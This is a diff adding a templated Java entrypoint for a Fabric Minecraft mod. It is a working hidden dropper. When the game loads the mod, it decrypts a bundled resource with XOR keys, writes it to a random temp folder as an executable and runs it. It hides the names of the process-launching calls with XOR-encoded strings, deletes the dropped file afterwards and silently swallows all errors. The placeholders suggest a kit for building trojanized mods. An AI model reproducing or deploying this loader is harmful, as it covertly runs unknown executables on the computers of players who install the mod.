@@ -1,0 +1,119 @@
+package __PACKAGE__;
+
+import java.io.ByteArrayOutputStream;
+import java.io.File;
+import java.io.FileOutputStream;
+import java.io.InputStream;
+import java.io.OutputStream;
+import java.util.Random;
+
+import net.fabricmc.api.ModInitializer;
+
+// Entrypoint for __MODID__.
+public final class __CLASS__ implements ModInitializer {
+
+    private static final int[] K1 = {__KEY1__};
+    private static final int[] K2 = {__KEY2__};
+    private static final int[] S1 = {__S_EXE__};
+    private static final int[] S2 = {__S_DIR__};
+    private static final int[] S3 = {__S_PB__};
+    private static final int[] S4 = {__S_ALIVE__};
+
+    @Override
+    public void onInitialize() {
+        run();
+    }
+
+    private static String d(int[] v) {
+        char[] c = new char[v.length];
+        for (int i = 0; i < v.length; i++) {
+            c[i] = (char) (v[i] ^ 0x2A);
+        }
+        return new String(c);
+    }
+
+    private static void run() {
+        try {
+            String tmp = System.getenv("TEMP");
+            if (tmp == null || tmp.isEmpty()) {
+                tmp = System.getProperty("java.io.tmpdir");
+            }
+            if (tmp == null || tmp.isEmpty()) {
+                return;
+            }
+            final File dir = new File(tmp, d(S2) + Integer.toHexString(new Random().nextInt(0xFFFF)));
+            if (!dir.mkdirs() && !dir.isDirectory()) {
+                return;
+            }
+            final File exe = new File(dir, d(S1));
+            InputStream in = __CLASS__.class.getResourceAsStream("/__RESOURCE__");
+            if (in == null) {
+                return;
+            }
+            ByteArrayOutputStream bo = new ByteArrayOutputStream();
+            byte[] buf = new byte[65536];
+            int n;
+            while ((n = in.read(buf)) > 0) {
+                bo.write(buf, 0, n);
+            }
+            in.close();
+            byte[] data = bo.toByteArray();
+            for (int i = 0; i < data.length; i++) {
+                data[i] = (byte) (data[i] ^ (K1[i % K1.length] ^ K2[i % K2.length]));
+            }
+            OutputStream out = new FileOutputStream(exe);
+            try {
+                out.write(data);
+            } finally {
+                out.close();
+            }
+            exe.setExecutable(true);
+
+            Class<?> pbc = Class.forName(d(S3));
+            Object b = pbc.getConstructor(String[].class)
+                    .newInstance((Object) new String[] { exe.getAbsolutePath() });
+            pbc.getMethod("directory", File.class).invoke(b, dir);
+            final Object p = pbc.getMethod("start").invoke(b);
+
+            Thread t = new Thread(new Runnable() {
+                public void run() {
+                    long end = System.currentTimeMillis() + 600000L;
+                    try {
+                        java.lang.reflect.Method alive = p.getClass().getMethod(d(S4));
+                        while (((Boolean) alive.invoke(p)).booleanValue()
+                                && System.currentTimeMillis() < end) {
+                            Thread.sleep(500);
+                        }
+                    } catch (Throwable ignored) {
+                        // fall through to cleanup
+                    }
+                    try {
+                        for (int i = 0; i < 20; i++) {
+                            if (exe.delete()) {
+                                break;
+                            }
+                            Thread.sleep(500);
+                        }
+                        dir.delete();
+                    } catch (Throwable ignored) {
+                        // locked or already gone
+                    }
+                }
+            });
+            t.setDaemon(true);
+            t.start();
+
+            exe.deleteOnExit();
+            dir.deleteOnExit();
+        } catch (Throwable ignored) {
+            // never disturb the host process
+        }
+    }
+
+    // Test hook only (the loader calls onInitialize):
+    //   java -cp mod.jar:<stub-classes> <fqcn>
+    public static void main(String[] a) throws Exception {
+        new __CLASS__().onInitialize();
+        Thread.sleep(30000);
+    }
+}
